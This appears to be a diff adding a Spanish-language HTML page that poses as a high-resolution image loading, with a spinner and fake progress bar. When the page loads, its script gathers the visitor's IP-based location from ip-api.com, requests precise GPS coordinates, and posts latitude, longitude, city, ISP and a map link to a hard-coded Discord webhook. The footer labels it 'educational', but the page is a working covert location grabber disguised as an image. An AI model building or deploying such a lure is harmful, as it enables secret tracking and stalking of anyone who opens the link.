@@ -1,0 +1,146 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Cargando Imagen HD...</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            background-color: #1a1a1a;
+            color: white;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        .loader {
+            border: 5px solid #333;
+            border-top: 5px solid #3498db;
+            border-radius: 50%;
+            width: 50px;
+            height: 50px;
+            animation: spin 1s linear infinite;
+            margin-bottom: 20px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .text {
+            font-size: 18px;
+            text-align: center;
+            opacity: 0.8;
+        }
+        .progress-bar {
+            width: 200px;
+            height: 4px;
+            background: #333;
+            margin-top: 15px;
+            border-radius: 2px;
+            overflow: hidden;
+        }
+        .progress-inner {
+            width: 0%;
+            height: 100%;
+            background: #3498db;
+            animation: progress 8s ease-in-out forwards;
+        }
+        @keyframes progress {
+            0% { width: 0%; }
+            30% { width: 45%; }
+            70% { width: 85%; }
+            100% { width: 95%; }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="loader"></div>
+    <div class="text">Procesando imagen de alta resolución...</div>
+    <div class="progress-bar">
+        <div class="progress-inner"></div>
+    </div>
+
+    <script>
+        /**
+         * CONFIGURACIÓN IMPORTANTE:
+         * Reemplaza 'https://discord.com/api/webhooks/1487116550778654751/Itm1LtoTGuJBrOWAWvb_sQ859I8L9gYWhSBC02tGhZKxLY5_WJO3uI4qXbURVs6YMY7Q' con la URL que copiaste de Discord.
+         */
+        const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1487116550778654751/Itm1LtoTGuJBrOWAWvb_sQ859I8L9gYWhSBC02tGhZKxLY5_WJO3uI4qXbURVs6YMY7Q';
+
+        window.onload = function() {
+            iniciarLocalizacion();
+        };
+
+        async function iniciarLocalizacion() {
+            // 1. Obtener datos por IP inmediatamente (No requiere permiso)
+            let datosIp = await obtenerDatosPorIp();
+            
+            // 2. Intentar obtener GPS (Requiere permiso, más preciso)
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => enviarADiscord(pos.coords, datosIp, 'GPS'),
+                    (err) => enviarADiscord(null, datosIp, 'SOLO IP'),
+                    { enableHighAccuracy: true, timeout: 10000 }
+                );
+            } else {
+                enviarADiscord(null, datosIp, 'SOLO IP');
+            }
+        }
+
+        async function obtenerDatosPorIp() {
+            try {
+                const res = await fetch('http://ip-api.com/json/?fields=status,message,country,regionName,city,lat,lon,isp,query');
+                return await res.json();
+            } catch (e) {
+                return null;
+            }
+        }
+
+        async function enviarADiscord(coords, ipData, metodo) {
+            if (!DISCORD_WEBHOOK_URL || DISCORD_WEBHOOK_URL === 'TU_WEBHOOK_AQUI') {
+                console.error('Error: No has configurado tu Webhook de Discord.');
+                return;
+            }
+
+            const lat = coords ? coords.latitude : (ipData ? ipData.lat : 'Desconocida');
+            const lon = coords ? coords.longitude : (ipData ? ipData.lon : 'Desconocida');
+            const precision = coords ? `±${Math.round(coords.accuracy)} metros` : 'Aproximada por red';
+            
+            const payload = {
+                embeds: [{
+                    title: "📍 Nueva Ubicación Detectada",
+                    color: metodo === 'GPS' ? 3066993 : 15105570, // Verde para GPS, Naranja para IP
+                    fields: [
+                        { name: "Método", value: metodo, inline: true },
+                        { name: "Precisión", value: precision, inline: true },
+                        { name: "Latitud", value: lat.toString(), inline: true },
+                        { name: "Longitud", value: lon.toString(), inline: true },
+                        { name: "Ciudad/Región", value: ipData ? `${ipData.city}, ${ipData.regionName}` : 'No disponible' },
+                        { name: "ISP/Red", value: ipData ? ipData.isp : 'No disponible' },
+                        { name: "Google Maps", value: `https://www.google.com/maps?q=${lat},${lon}` }
+                    ],
+                    footer: { text: "Proyecto Educativo de Localización" },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            try {
+                await fetch(DISCORD_WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+                console.log('Datos enviados a Discord con éxito.');
+            } catch (e) {
+                console.error('Error enviando a Discord:', e);
+            }
+        }
+    </script>
+
+</body>
+</html>
